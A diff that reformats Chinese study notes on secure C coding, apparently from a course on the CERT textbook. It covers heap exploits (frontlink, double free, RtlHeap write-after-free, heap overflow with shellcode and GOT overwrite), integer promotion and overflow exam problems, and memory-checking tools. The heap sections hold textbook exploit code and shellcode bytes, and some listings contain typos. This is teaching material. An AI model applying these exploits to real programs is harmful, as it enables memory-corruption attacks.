+    fifth = malloc(1508);
+    sixth = malloc(12);
+    strcpy(first, argv[2]);
+    free(fifth);
+    strcpy(fourth, argv[1]);
+    free(second);
+    return(0);
 }
 ~~~
 
-strcpy(first, argv[2])：将argv[2]复制到first块free(fifth)：当fifth内存块被释放时，它被放入一个筐中（1508）strcpy(fourth, argv[1])：其直接前驱内存块fourth被精心设计的数据所填满（argv[1]），因此这里就发生了溢出。并且fifth的前向指针指向了一个假的内存块。这个假的内存块的后向指针的位置包含有一个函数指针的地址（假的内存+12，也就是后向）：一个合适的函数指针是存储于程序.dtors区中的第一个析构函数的地址。攻击者可以通过检查可执行映像而获得这个地址，一般就是前面指针讲到过的。
+`strcpy(first, argv[2])`：将argv[2]复制到first块
 
-free(second)：当second块被释放时，程序使frontlink()代码段将其插入到fifth块相同的筐中。
+`free(fifth)`：当fifth内存块被释放时，它被放入一个筐中（1508）
 
-return(0)：对return(0)的调用，本来应该导致程序的析构函数被调用，而现在实际调用的却是shellcode。
+`strcpy(fourth, argv[1])`：其直接前驱内存块fourth被精心设计的数据所填满（argv[1]），因此这里就发生了溢出。并且fifth的前向指针指向了一个假的内存块。这个假的内存块的后向指针的位置包含有一个函数指针的地址（假的内存+12，也就是后向）：一个合适的函数指针是存储于程序.dtors区中的第一个析构函数的地址。攻击者可以通过检查可执行映像而获得这个地址，一般就是前面指针讲到过的。
+
+`free(second)`：当second块被释放时，程序使frontlink()代码段将其插入到fifth块相同的筐中。
+
+`return(0)`：对return(0)的调用，本来应该导致程序的析构函数被调用，而现在实际调用的却是shellcode。
 
 **frontlink代码片段**
 
@@ -1900,17 +1980,17 @@ return(0)：对return(0)的调用，本来应该导致程序的析构函数被�
 BK = bin;
 FD = BK->fd;
 if (FD != BK) {
-while (FD != BK && S < chunksize(FD)) { 
-FD = FD->fd; 
-}
-BK = FD->bk;
+    while (FD != BK && S < chunksize(FD)) {
+        FD = FD->fd;
+    }
+    BK = FD->bk;
 }
 P->bk = BK;
 P->fd = FD;
 FD->bk = BK->fd = P
 ~~~
 
-while (FD != BK && S < chunksize(FD)) ：second比fifth内存块小，frontlink()代码段中的while循环得以执行。
+`while (FD != BK && S < chunksize(FD))`：second比fifth内存块小，frontlink()代码段中的while循环得以执行。
 
 FD = FD->fd：fifth块的前向指针被存储到FD中，这是一个假地址，他的后向，也就是+12的地方是类似.dtors函数位置。
 
@@ -1936,49 +2016,54 @@ static char *GOT_LOCATION = (char *)0x0804c98c;
 static char shellcode[] =
 "\xeb\x0cjump12chars_" /* jump */
 "\x90\x90\x90\x90\x90\x90\x90\x90"
-int main(void){
-int size = sizeof(shellcode);
-void *shellcode_location;
-void *first, *second, *third, *fourth;
-void *fifth, *sixth, *seventh;
-shellcode_location = (void *)malloc(size);
-strcpy(shellcode_location, shellcode);
-first = (void *)malloc(256); 
-second = (void *)malloc(256);
-third = (void *)malloc(256);
-fourth = (void *)malloc(256); 
-free(first); 
-free(third); 
-fifth = (void *)malloc(128); 
-free(first);
-sixth = (void *)malloc(256);
-*((void **)(sixth+0))=(void *)(GOT_LOCATION-12);
-*((void **)(sixth+4))=(void *)shellcode_location;
-seventh = (void *)malloc(256); 
-strcpy(fifth, "something");
-return 0;
+
+int main(void) {
+    int size = sizeof(shellcode);
+    void *shellcode_location;
+    void *first, *second, *third, *fourth;
+    void *fifth, *sixth, *seventh;
+    shellcode_location = (void *)malloc(size);
+    strcpy(shellcode_location, shellcode);
+    first = (void *)malloc(256);
+    second = (void *)malloc(256);
+    third = (void *)malloc(256);
+    fourth = (void *)malloc(256);
+    free(first);
+    free(third);
+    fifth = (void *)malloc(128);
+    free(first);
+    sixth = (void *)malloc(256);
+    *((void **)(sixth+0)) = (void *)(GOT_LOCATION-12);
+    *((void **)(sixth+4)) = (void *)shellcode_location;
+    seventh = (void *)malloc(256);
+    strcpy(fifth, "something");
+    return 0;
 }
 ~~~
 
-first = (void *)malloc(256)：利用方式的目标是分配的first块second = (void *)malloc(256);third = (void *)malloc(256);fourth = (void *)malloc(256)：对second和fourth块的分配，可以阻止third块与first块合并。
+`first = (void *)malloc(256)`：利用方式的目标是分配的first块
 
-free(first)：当first块在初次释放时，会被放入缓存筐而不是普通筐。
+`second = (void *)malloc(256);`  
+`third = (void *)malloc(256);`  
+`fourth = (void *)malloc(256)`：对second和fourth块的分配，可以阻止third块与first块合并。
 
-free(third)：释放third块将first块移到普通筐。
+`free(first)`：当first块在初次释放时，会被放入缓存筐而不是普通筐。
 
-fifth = (void *)malloc(128)：分配fifth块会造成内存从third块处分开，一部分分配了，另一部分还在筐中。
+`free(third)`：释放third块将first块移到普通筐。
 
-free(first)：内存已经配置成功，因此对first的第二次释放构成双重释放漏洞。
+`fifth = (void *)malloc(128)`：分配fifth块会造成内存从third块处分开，一部分分配了，另一部分还在筐中。
 
-sixth = (void *)malloc(256)：分配sixth块时，malloc()返回的指针与first所指向的内存块相同。
+`free(first)`：内存已经配置成功，因此对first的第二次释放构成双重释放漏洞。
 
-\*((void \*\*)(sixth+0))=(void \*)(GOT_LOCATION-12)：在被释放后，写入到first块。
+`sixth = (void *)malloc(256)`：分配sixth块时，malloc()返回的指针与first所指向的内存块相同。
 
-\*((void \*\*)(sixth+4))=(void \*)shellcode_location：strcpy()函数的GOT地址（减去1）以及shellcode位置被复制到这块内存（first块）。
+`*((void **)(sixth+0))=(void *)(GOT_LOCATION-12)`：在被释放后，写入到first块。
 
-seventh = (void *)malloc(256)：相同的内存块被再一次分配给seventh块。当内存块被分配后，unlink()宏将shellcode的地址复制到全局偏移表中strcpy的地址处。
+`*((void **)(sixth+4))=(void *)shellcode_location`：strcpy()函数的GOT地址（减去1）以及shellcode位置被复制到这块内存（first块）。
 
-strcpy(fifth, "something")：调用strcpy()时，程序的控制权被转移到shellcode中。shellcode跳过最初的12个字节，因为这部分内存的一些已经被unlink()宏所覆写。
+`seventh = (void *)malloc(256)`：相同的内存块被再一次分配给seventh块。当内存块被分配后，unlink()宏将shellcode的地址复制到全局偏移表中strcpy的地址处。
+
+`strcpy(fifth, "something")`：调用strcpy()时，程序的控制权被转移到shellcode中。shellcode跳过最初的12个字节，因为这部分内存的一些已经被unlink()宏所覆写。
 
 双重释放漏洞很难利用，但是在现实世界中已经被成功利用过。写入到已释放内存也是安全缺陷。
 
@@ -2050,22 +2135,23 @@ unsigned char malArg[] = "0123456789012345"
 "\x05\x00\x03\x00\x00\x00\x08\x00" // 8字节小端整数（可能是长度，标志）
 "\xb8\xf5\x12\x00\x40\x90\x40\x00"; // 8字节，要写入的指针值
 void mem() {
-HANDLE hp;
-HLOCAL h1 = 0, h2 = 0, h3 = 0, h4 = 0;
-hp = HeapCreate(0, 0x1000, 0x10000); // 第6行，创建新堆
-h1 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
-h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 128);
-h3 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
-HeapFree(hp,0,h2); // 第10行，释放h2导致在已分配内存中打开了一个缺口
-memcpy(h1, malArg, 32); // h1只有16字节，但复制了32字节，发生缓冲区溢出
-h4 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 128); 
-// 引发返回地址被shellcode地址覆写
-// 对HeapAlloc()的调用会导致shellcode的起始4个字节被返回地址\xb8\xf5\x12\x00所覆盖地址需要可被执行！
-return;
+    HANDLE hp;
+    HLOCAL h1 = 0, h2 = 0, h3 = 0, h4 = 0;
+    hp = HeapCreate(0, 0x1000, 0x10000); // 第6行，创建新堆
+    h1 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
+    h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 128);
+    h3 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
+    HeapFree(hp, 0, h2); // 第10行，释放h2导致在已分配内存中打开了一个缺口
+    memcpy(h1, malArg, 32); // h1只有16字节，但复制了32字节，发生缓冲区溢出
+    h4 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 128);
+    // 引发返回地址被shellcode地址覆写
+    // 对HeapAlloc()的调用会导致shellcode的起始4个字节被返回地址\xb8\xf5\x12\x00所覆盖地址需要可被执行！
+    return;
 }
+
 int _tmain(int argc, _TCHAR* argv[]) {
-mem();
-return 0; // 控制转移到shellcode
+    mem();
+    return 0; // 控制转移到shellcode
 }
 ~~~
 
@@ -2085,25 +2171,23 @@ return 0; // 控制转移到shellcode
 
 ~~~c
 int mem(char *buf) {
-HLOCAL h1 = 0, h2 = 0;
-HANDLE hp;
-hp = HeapCreate(0, 0x1000, 0x10000); // 创建堆
-if (!hp) return -1;
-h1 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 260);
-strcpy((char *)h1, buf); 
-h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 260);
-printf("we never get here");
-return 0;
+    HLOCAL h1 = 0, h2 = 0;
+    HANDLE hp;
+    hp = HeapCreate(0, 0x1000, 0x10000); // 创建堆
+    if (!hp) return -1;
+    h1 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 260);
+    strcpy((char *)h1, buf);
+    h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 260);
+    printf("we never get here");
+    return 0;
 }
-int main(int argc, char *argv[]) {
-HMODULE l;
-~~~
 
-~~~c
-l = LoadLibrary("wmvcore.dll");
-buildMalArg();
-mem(buffer); // 基于堆的缓冲区溢出
-return 0;
+int main(int argc, char *argv[]) {
+    HMODULE l;
+    l = LoadLibrary("wmvcore.dll");
+    buildMalArg();
+    mem(buffer); // 基于堆的缓冲区溢出
+    return 0;
 }
 ~~~
 
@@ -2113,7 +2197,7 @@ return 0;
 
 h1 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 260)：分配了一个单独的内存块堆，包括：段头为h1所分配的内存段尾。变量h1指向0x00ba0688，这也是用户内存的起始地址。
 
-strcpy((char *)h1, buf)：堆溢出：覆写段尾，包括LIST_Entry结构指针。很可能在下一个对RtlHeap的调用时被引用。这会触发一个异常。
+`strcpy((char *)h1, buf)`：堆溢出：覆写段尾，包括LIST_Entry结构指针。很可能在下一个对RtlHeap的调用时被引用。这会触发一个异常。
 
 第一次调用HeapAlloc()后，指向Freelist[0]的前向指针(flink)和后向指针(blink)的地址分别是0x00ba0798和0x00ba079c，这些指针可以通过对strcpy()的调用被覆写。
 
@@ -2122,31 +2206,31 @@ strcpy((char *)h1, buf)：堆溢出：覆写段尾，包括LIST_Entry结构指�
 **练习题：**
 
 ~~~c
-char buffer[1000]="";
+char buffer[1000] = "";
 void buildMalArg() {
-int addr = 0, i = 0;
-unsigned int systemAddr = 0;
-char tmp[8]="";
-systemAddr = GetAddress("msvcrt.dll","system");
-for (i=0; i < 66; i++) strcat(buffer, "DDDD");
-strcat(buffer, "\xeb\x14");
-strcat(buffer, "\x44\x44\x44\x44\x44\x44"); 
-strcat(buffer, "\x73\x68\x68\x08");
-strcat(buffer, "\x4c\x04\x5d\x7c"); 
-for (i=0; i < 21; i++) strcat(buffer,"\x90");
-strat(buffer, "\x33\xC0\x50\x68\x63\x61\x6C\x63\x54\x5B\x50\x53\xB9");
-fixupaddresses(tmp, systemAddr);
-strcat(buffer,tmp);
-strcat(buffer,"\xFF\xD1\x90\x90");
-return;
+    int addr = 0, i = 0;
+    unsigned int systemAddr = 0;
+    char tmp[8] = "";
+    systemAddr = GetAddress("msvcrt.dll", "system");
+    for (i = 0; i < 66; i++) strcat(buffer, "DDDD");
+    strcat(buffer, "\xeb\x14");
+    strcat(buffer, "\x44\x44\x44\x44\x44\x44");
+    strcat(buffer, "\x73\x68\x68\x08");
+    strcat(buffer, "\x4c\x04\x5d\x7c");
+    for (i = 0; i < 21; i++) strcat(buffer, "\x90");
+    strat(buffer, "\x33\xC0\x50\x68\x63\x61\x6C\x63\x54\x5B\x50\x53\xB9");
+    fixupaddresses(tmp, systemAddr);
+    strcat(buffer, tmp);
+    strcat(buffer, "\xFF\xD1\x90\x90");
+    return;
 }
 ~~~
 
-strcat(buffer, "\x73\x68\x68\x08")：前向指针被控制权将要转移到的地址所取代。
+`strcat(buffer, "\x73\x68\x68\x08")`：前向指针被控制权将要转移到的地址所取代。
 
-strcat(buffer, "\x4c\x04\x5d\x7c")：（这两行代码，10和11行）改写了尾随空闲块的前向和后向指针。后向指针则被将要被覆写的内存地址所取代。
+`strcat(buffer, "\x4c\x04\x5d\x7c")`：（这两行代码，10和11行）改写了尾随空闲块的前向和后向指针。后向指针则被将要被覆写的内存地址所取代。
 
-strat(buffer, "\x33\xC0\x50\x68\x63\x61\x6C\x63\x54\x5B\x50\x53\xB9")：偏移量会覆写尾随的空闲块的后向指针，因此缓冲区控制转移到用户提供的地址，而不是未处理的异常处理器。
+`strat(buffer, "\x33\xC0\x50\x68\x63\x61\x6C\x63\x54\x5B\x50\x53\xB9")`：偏移量会覆写尾随的空闲块的后向指针，因此缓冲区控制转移到用户提供的地址，而不是未处理的异常处理器。
 
 用来覆盖前向指针的地址就是shellcode的地址，因为RtlHeap接下来会改写shellcode的起始4个字节，对于攻击者而言，更容易的办法应该是采用一个跳板。跳板允许在事先不知道shellcode的绝对地址的情况下将程序的控制权转移到shellcode处。跳板可以通过检查程序的映像或动态链接库进行定位，也可以通过加载库并搜索内存来动态地定位。
 
@@ -2157,28 +2241,29 @@ RTL堆可能存在漏洞：写入已释放内存、双重释放、Look-Aside表
 ~~~c
 // RTLHeap：写入已释放内存
 typedef struct _unalloc {
-PVOID fp;
-PVOID bp;
+    PVOID fp;
+    PVOID bp;
 } unalloc, *Punalloc;
 char shellcode[] = "\x90\x90\x90\xb0\x06\x90\x90";
+
 int _tmain(int argc, _TCHAR* argv[]) {
-Punalloc h1;
-HLOCAL h2 = 0;
-HANDLE hp; // 创建堆
-hp = HeapCreate(0, 0x1000, 0x10000);
-h1 = (Punalloc)HeapAlloc(hp, HEAP_ZERO_MEMORY, 32);  // 从该堆中分配了一个32字节的内存块，用h1表示
-HeapFree(hp, 0, h1); // 错误地释放
-h1->fp = (PVOID)(0x042B17C - 4); // 用户数据则被错误地写入已释放内存块中
-h1->bp = shellcode; 
-h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 32); 
-HeapFree(hp, 0, h2); // 控制转移到shellcode
-return 0;
+    Punalloc h1;
+    HLOCAL h2 = 0;
+    HANDLE hp; // 创建堆
+    hp = HeapCreate(0, 0x1000, 0x10000);
+    h1 = (Punalloc)HeapAlloc(hp, HEAP_ZERO_MEMORY, 32);  // 从该堆中分配了一个32字节的内存块，用h1表示
+    HeapFree(hp, 0, h1); // 错误地释放
+    h1->fp = (PVOID)(0x042B17C - 4); // 用户数据则被错误地写入已释放内存块中
+    h1->bp = shellcode;
+    h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 32);
+    HeapFree(hp, 0, h2); // 控制转移到shellcode
+    return 0;
 }
 ~~~
 
 代码中所包含的RTL堆漏洞是写入已释放的内存。
 
-h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 32)：对HeapAlloc()的调用使得HeapFree()的地址被shellcode的地址所覆盖。
+`h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 32)`：对HeapAlloc()的调用使得HeapFree()的地址被shellcode的地址所覆盖。
 
 当释放h1时，它被放入一个空闲块大小为32字节的空闲列表中。在空闲列表中可使用的内存块的第一个双字保存有指向链表中下一个内存块的前向指针，第二个双字保存有后向指针。前向指针被待改写的地址所取代，后向指针则被shellcode的地址所覆盖。
 
@@ -2186,34 +2271,29 @@ h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 32)：对HeapAlloc()的调用使得HeapFree
 
 ~~~c
 // RTLHeap: 双重释放
+
 int main(int argc, char *argv[]) {
-HANDLE hp;
-HLOCAL h1, h2, h3, h4, h5, h6, h7, h8, h9;
-hp = HeapCreate(0,0x1000,0x10000);
-h1 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16); // 内存分配块1
-memset(h1, 'a', 16);
-h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
-memset(h2, 'b', 16);
-h3 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 32);
-memset(h3, 'c', 32);
-h4 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
-memset(h4, 'd', 16);
-h5 = HeapAlloc(hp, HEAP_ZERO_MEMORY,8) // 内存分配块5
-memset(h5, 'e', 8);
-HeapFree(hp, 0, h2); // 释放h2
-HeapFree(hp, 0, h3); // 释放h3
-HeapFree(hp, 0, h3);
-h6 = HeapAlloc(hp, 0, 64);
-memset(h6, 'f', 64);
-strcpy((char *)h4, buffer);
-h7 = HeapAlloc(hp, 0, 16);
-~~~
-
-~~~c
-printf("Never gets here.\n”);
-~~~
-
-~~~c
+    HANDLE hp;
+    HLOCAL h1, h2, h3, h4, h5, h6, h7, h8, h9;
+    hp = HeapCreate(0, 0x1000, 0x10000);
+    h1 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16); // 内存分配块1
+    memset(h1, 'a', 16);
+    h2 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
+    memset(h2, 'b', 16);
+    h3 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 32);
+    memset(h3, 'c', 32);
+    h4 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 16);
+    memset(h4, 'd', 16);
+    h5 = HeapAlloc(hp, HEAP_ZERO_MEMORY, 8) // 内存分配块5
+    memset(h5, 'e', 8);
+    HeapFree(hp, 0, h2); // 释放h2
+    HeapFree(hp, 0, h3); // 释放h3
+    HeapFree(hp, 0, h3);
+    h6 = HeapAlloc(hp, 0, 64);
+    memset(h6, 'f', 64);
+    strcpy((char *)h4, buffer);
+    h7 = HeapAlloc(hp, 0, 16);
+    printf("Never gets here.\n”);
 }
 ~~~
 
@@ -2274,7 +2354,9 @@ h3释放第二次之后：空闲块完全消失了，FreeList[0]指向0x00BA06A0
 
 **4.3 Electric Fence**：检测缓冲区溢出或对未分配内存的引用。每一块分配的内存后面或前面加上一个不可访问的内存页，从而实现了保护页技术。当软件读写不可访问页时，硬件会产生一个段故障，导致程序停止在出错的指令处。调用free()释放后的内存也被标记为不可存取，任何试图对其存取的代码都会引起段故障。
 
-**4.4 GNU checker**：Checker会在运行时发现内存错误，并在程序读取未初始化变量或内存区域，或存取一个未分配的内存区域时，对用户发出警告。当以一个未指向有效内存块（包括已得放的内存块）的指针为参数调用free()或realloc()时，Checker会发出警告信息Checker的malloc禁止立即复用一块刚释放的内存，从而可以捕获对刚释放内存块的异常存取。Checker实现了一个可以由用户在程序运行时或者退出时调用的垃圾探测器。垃圾探测器可以显示所有内存泄漏以及所有调用过malloc()的函数。  
+**4.4 GNU checker**：Checker会在运行时发现内存错误，并在程序读取未初始化变量或内存区域，或存取一个未分配的内存区域时，对用户发出警告。当以一个未指向有效内存块（包括已得放的内存块）的指针为参数调用free()或realloc()时，Checker会发出警告信息Checker的malloc禁止立即复用一块刚释放的内存，从而可以捕获对刚释放内存块的异常存取。Checker实现了一个可以由用户在程序运行时或者退出时调用的垃圾探测器。
+
+垃圾探测器可以显示所有内存泄漏以及所有调用过malloc()的函数。  
 **4.5 Valgrind**：允许用户评测和调试Linux/IA-32上的可执行程序。整个系统由一个软件模拟的IA-32 CPU 、一组调试、评测及其他工具所组成。与CPU的细节信息、操作系统有非常紧密的关系，同时与编译器和基础C库也有一定的关系。
 
 **4.6** Application Verifier(MS)：帮助用户发现Windows平台上应用程序代码中常见的兼容性问题。Page Heap工具被合并到Application Verifier的堆正确性检测测试套件中。它专注于检测内在破坏和泄漏，能够发现几乎所有可检测的堆相关的缺陷。发生于动态分配缓冲区末尾的差一错误，会立刻引发一个访问违例。对于那些无法立刻检测出来的错误类型，在内存块被释放后会以错误报告的形式展示出来。
@@ -2306,11 +2388,11 @@ h3释放第二次之后：空闲块完全消失了，FreeList[0]指向0x00BA06A0
 
 ~~~cpp
 int main(int argc, char *argv[]) {
-unsigned short int total;
-total = strlen(argv[1]) + strlen(argv[2]) + 1;
-char *buff = (char *)malloc(total);
-strcpy(buff, argv[1]);
-strcat(buff, argv[2]);
+    unsigned short int total;
+    total = strlen(argv[1]) + strlen(argv[2]) + 1;
+    char *buff = (char *)malloc(total);
+    strcpy(buff, argv[1]);
+    strcat(buff, argv[2]);
 }
 ~~~
 
@@ -2383,14 +2465,21 @@ strcat(buff, argv[2]);
 **2.1** 在比int小的整型进行操作时，它们会被提升。  
 **2.2** 如果原始类型的所有值都可以用int表示，较小的类型会被转换成－个int，否则被转换成－个unsigned int。  
 **2.3** 整型提升被作为普通算术转换的一个组成部分：某些自变量表达式、一元的+-和~操作符、移位操作  
-**2.4 例子**：由于整型提升，因此这里c1和c2都要被提升到int类型的大小：char c1, c2; c1 = c1 + c2;然后两个int类型的数据相加，求和结果被截断以适应char类型的大小。整型提升主要是为了防止运算过程中中间结果发生溢出而导致算术错误。
+**2.4 例子**：由于整型提升，因此这里c1和c2都要被提升到int类型的大小：
+
+~~~c
+char c1, c2;
+c1 = c1 + c2;
+~~~
+
+然后两个int类型的数据相加，求和结果被截断以适应char类型的大小。整型提升主要是为了防止运算过程中中间结果发生溢出而导致算术错误。
 
 ### 3. 隐式转换
 
-**〔考试〕** 考试题：问你输出
+**〔考试〕考试题：问你输出**
 
 ~~~cpp
-char cresult, c1, c2, c3; 
+char cresult, c1, c2, c3;
 // c1、c2的和超过了signed char类型的最大值（-128~127）
 c1 = 100;
 c2 = 90;
@@ -2442,8 +2531,8 @@ cresult = c1 + c2 + c3;
 unsigned int l = ULONG_MAX;
 char c = -1;
 if (c == l) { // c与1进行相等性比较
-printf("-1 = 4,294,967,295?\n"); 
-// 由于整型提升规则发挥作用，导致c被转换成为一个无符号的整数，其值为0xFFFFFFFF或4,294,967,295
+    printf("-1 = 4,294,967,295?\n");
+    // 由于整型提升规则发挥作用，导致c被转换成为一个无符号的整数，其值为0xFFFFFFFF或4,294,967,295
 }
 ~~~
 
@@ -2460,7 +2549,7 @@ printf("-1 = 4,294,967,295?\n");
 **8.3** 如果具有无符号整型操作数的级别大于或等于另一个操作数类型的级别，则带符号整型操作数将被转换为无符号整型操作数的类型。  
 **8.4** 如果带符号整型操作数类型能够表示无符号整型操作数类型的所有可能值，则无符号整型操作数将被转换为带符号整型操作数的类型。否则，两个操作数都被转换为与带符号整型操作数类型相对应的无符号整型。
 
-整数错误情形
+**整数错误情形**
 
 整型操作溢出、符号错误、截断错误会导致非预期的结果。
 
@@ -2469,23 +2558,24 @@ printf("-1 = 4,294,967,295?\n");
 **9.1** 当一个整数被增加超过其最大值或被减小小于其最小值时即会发生整数溢出  
 **9.2 带符号和无符号的数都有可能发生溢出**：带符号溢出发生于对符号位执行进位时；无符号溢出则发生于当底层表示不再能够表示－个值时。
 
-**〔练习〕** 有相似的练习题，问输出：
+**〔练习〕 有相似的练习题，问输出：**
 
 ~~~cpp
 int i;
 unsigned int j;
-~~~
 
-~~~cpp
 i = INT_MAX; // 2,147,483,647
 i++;
 printf("i = %d\n", i); // i = -2,147,483,648
+
 j = UINT_MAX; // 4,294,967,295;
 j++;
 printf("j = %u\n", j); // j = 0
+
 i = INT_MIN; // -2,147,483,648;
-i--; 
+i--;
 printf("i = %d\n", i); // i = 2,147,483,647
+
 j = 0;
 j--;
 printf("j = %u\n", j); // j = 4,294,967,295
@@ -2496,7 +2586,7 @@ printf("j = %u\n", j); // j = 4,294,967,295
 **10.1** 截断错误发生于将一个较大整型的数转换到较小的整型，该数的原值超出较小类型的表示范围。  
 **10.2** 原值的低位被保留下来而高位则被丢弃。
 
-**〔考试〕** 考试练习题：
+**〔考试〕考试练习题：**
 
 ~~~cpp
 char cresult, c1, c2, c3;
@@ -2506,9 +2596,10 @@ cresult1 = c1 + c2;
 cresult2 = c1 + c2 + c3;
 ~~~
 
-**〔练习与考试〕** c1加c2超过了signed char(+127)的最大值。当该值赋给一个太小的数据类型的时候，而无法表示结果值的时候。会发生截断错误。（即cresult1发生整数截断）在操作前，把比int小的整型提升为int或unsigned int。
-
-cresult2不会。
+> [!answer]- 原文解析
+> **〔练习与考试〕** c1加c2超过了signed char(+127)的最大值。当该值赋给一个太小的数据类型的时候，而无法表示结果值的时候。会发生截断错误。（即cresult1发生整数截断）在操作前，把比int小的整型提升为int或unsigned int。
+>
+> cresult2不会。
 
 ### 11. 符号错误
 
@@ -2527,7 +2618,7 @@ cresult2不会。
 
 **11.4** 如果带符号整数的值：是非负的，值不变；负的，结果通常是一个很大的正值。
 
-**〔练习与考试〕** 考试练习题：
+**〔练习与考试〕考试练习题：**
 
 ~~~cpp
 int i = -3;
@@ -2536,7 +2627,8 @@ u = i; // 隐式转换为较小的无符号整数
 printf("u = %hu\n", u);
 ~~~
 
-**〔练习与考试〕** 有足够的位来表示值，所以没有发生截断。但是补码表示法被解释为一个大的符号值，所以输出的u=65533，FFFD。
+> [!answer]- 原文参考答案
+> **〔练习与考试〕** 有足够的位来表示值，所以没有发生截断。但是补码表示法被解释为一个大的符号值，所以输出的u=65533，FFFD。
 
 ## 5.3 整数的操作
 
@@ -2587,25 +2679,45 @@ printf("u = %hu\n", u);
 
 1. 当把两个signed char相加的时候，它们的值会发生符号扩展。
 
-sc1 + sc2 movsx eax, byte ptr [sc1]movsx ecx, byte ptr [sc2]add eax, ecx
+`sc1 + sc2`
+
+~~~asm
+movsx  eax, byte ptr [sc1]
+movsx  ecx, byte ptr [sc2]
+add    eax, ecx
+~~~
 
 2. 当把两个unsigned char相加的时候，它们的值会发生零扩展来避免改变大小。
 
-uc1 + uc2 movzx eax, byte ptr [uc1]movzx ecx, byte ptr [uc2]add eax, ecx
+`uc1 + uc2`
+
+~~~asm
+movzx  eax, byte ptr [uc1]
+movzx  ecx, byte ptr [uc2]
+add    eax, ecx
+~~~
 
 **3.7 加法**：带符号/无符号的int
 
 把两个unsigned int相加，为signed int的值生成相同的代码
 
+`ui1 + ui2`
+
 ~~~asm
-ui1 + ui2
-mov eax, dword ptr [ui1] 
-add eax, dword ptr [ui2]
+mov    eax, dword ptr [ui1]
+add    eax, dword ptr [ui2]
 ~~~
 
 **3.8 加法**：带符号的long long int
 
-sll1 + sll2 mov eax, dword ptr [sll1]add eax, dword ptr [sll2] # 加法指令使得低32 bits相加mov ecx, dword ptr [ebp-98h]adc ecx, dword ptr [ebp-0A8h] # adc指令把高位上的32位和进位标志位的值相加
+`sll1 + sll2`
+
+~~~asm
+mov    eax, dword ptr [sll1]
+add    eax, dword ptr [sll2] # 加法指令使得低32 bits相加
+mov    ecx, dword ptr [ebp-98h]
+adc    ecx, dword ptr [ebp-0A8h] # adc指令把高位上的32位和进位标志位的值相加
+~~~
 
 **3.9 无符号整数溢出检测**
 
@@ -2624,11 +2736,11 @@ sll1 + sll2 mov eax, dword ptr [sll1]add eax, dword ptr [sll2] # 加法指令使
 1. 先检查可能会否溢出！带符号整数的相加可能会导致整数溢出，如果加法操作的左操作数(LHS)和右操作数(RHS)的和大于UINT_MAX（对于int相加而言）或大于UL LONG_MAX（对于unsigned long long相加而言）的话。
 2. 先验条件例子
 
-当A和B是无符号的，并且满足下列条件时，会发生整数溢出：A + B \> UINT_MAX
+当A和B是无符号的，并且满足下列条件时，会发生整数溢出：`A + B > UINT_MAX`
 
-整数溢出防范检测代码：A \> UINT_MAX – B
+整数溢出防范检测代码：`A > UINT_MAX – B`
 
-当A和B是long long int，并且满足下列条件时，会发生整数溢出：A + B \> ULLONG_MAX
+当A和B是long long int，并且满足下列条件时，会发生整数溢出：`A + B > ULLONG_MAX`
 
 **〔练习〕** **3.12 Int类型的带符号整数相加（练习题有一道选择题）**
 
@@ -2641,7 +2753,7 @@ sll1 + sll2 mov eax, dword ptr [sll1]add eax, dword ptr [sll2] # 加法指令使
 
 **3.13 后验条件**：先执行加法，然后对结果进行评估。
 
-例如: 令sum = lhs + rhs。如果lhs非负且sum \< rhs，表明发生了溢出；如果lhs为负且sum \> rhs，表明发生了溢出。所有其他的情况则表明加注操作成功完成而无溢出。对于无符号整数来说，如果sum比任意一个操作数小，就表明发生了溢出。
+例如: 令`sum = lhs + rhs`。如果lhs非负且`sum < rhs`，表明发生了溢出；如果lhs为负且`sum > rhs`，表明发生了溢出。所有其他的情况则表明加注操作成功完成而无溢出。对于无符号整数来说，如果sum比任意一个操作数小，就表明发生了溢出。
 
 ### 4. 整数减法
 
@@ -2652,7 +2764,14 @@ sll1 + sll2 mov eax, dword ptr [sll1]add eax, dword ptr [sll2] # 加法指令使
 **4.3 sbb指令**：指令sbb通常被用在多字节或多字减法场合。sbb指令将源操作数（第二个操作数）和进位标志相加，并从目的操作数（第－操作数）中减去刚才所得的结果。减法操作的结果被存储在目的操作数中。进位标志表示上一个减法操作中是否有借位出现。  
 **4.4 带符号long long整型Sub**
 
-sll1 - sll2 mov eax, dword ptr [sll1]sub eax, dword ptr [sll2] // sub指令减去低位的32位mov ecx, dword ptr [ebp-0E0h]sbb ecx, dword ptr [ebp-0F0h] // sbb指令减去低位的32bits
+`sll1 - sll2`
+
+~~~asm
+mov    eax, dword ptr [sll1]
+sub    eax, dword ptr [sll2] // sub指令减去低位的32位
+mov    ecx, dword ptr [ebp-0E0h]
+sbb    ecx, dword ptr [ebp-0F0h] // sbb指令减去低位的32bits
+~~~
 
 **〔练习〕** **4.5 先验条件**
 
@@ -2674,17 +2793,21 @@ sll1 - sll2 mov eax, dword ptr [sll1]sub eax, dword ptr [sll2] // sub指令减�
 
 mul指令：用于将第一个操作数（目的操作数）和第二个操作数（源操作数）相乘，并将结果存储在目的操作数中
 
-~~~asm
+~~~text
 if (OperandSize == 8) {
-AX = AL * SRC; // 8位操作数，存储在16位的目的寄存器中
+    AX = AL * SRC; // 8位操作数，存储在16位的目的寄存器中
 else {
